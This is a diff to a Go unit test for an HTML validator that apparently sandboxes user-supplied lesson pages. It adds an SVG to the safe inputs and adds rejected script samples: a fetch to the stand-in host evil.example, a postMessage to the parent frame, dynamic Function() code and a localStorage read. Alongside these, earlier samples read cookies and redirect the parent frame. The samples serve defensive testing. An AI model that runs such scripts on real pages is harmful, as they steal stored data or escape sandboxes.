@@ -11,6 +11,7 @@ func TestValidateRejectsNetworkAndFrameEscape(t *testing.T) {
 		"<p>ok</p>",
 		"<h1>lesson</h1><script>const x = 1 + 2;</script>",
 		"<style>body { color: red; }</style>",
+		`<svg xmlns="http://www.w3.org/2000/svg"><circle cx="5" cy="5" r="4"/></svg>`,
 	} {
 		if _, _, err := Validate("Title", "Description", html); err != nil {
 			t.Fatalf("safe html rejected: %v", err)
@@ -23,6 +24,10 @@ func TestValidateRejectsNetworkAndFrameEscape(t *testing.T) {
 		`<form action="/x"></form>`,
 		`<script>fetch("/api/me")</script>`,
 		`<script>window.parent.location = "x"</script>`,
+		`<script>parent.postMessage("x", "*")</script>`,
+		`<script>fetch("//evil.example/x")</script>`,
+		`<script>Function("return 1")()</script>`,
+		`<script>localStorage.getItem("a")</script>`,
 		`<script>document.cookie</script>`,
 		`<a href="https://example.com">x</a>`,
 		`<script>localStorage.setItem("a", "b")</script>`,
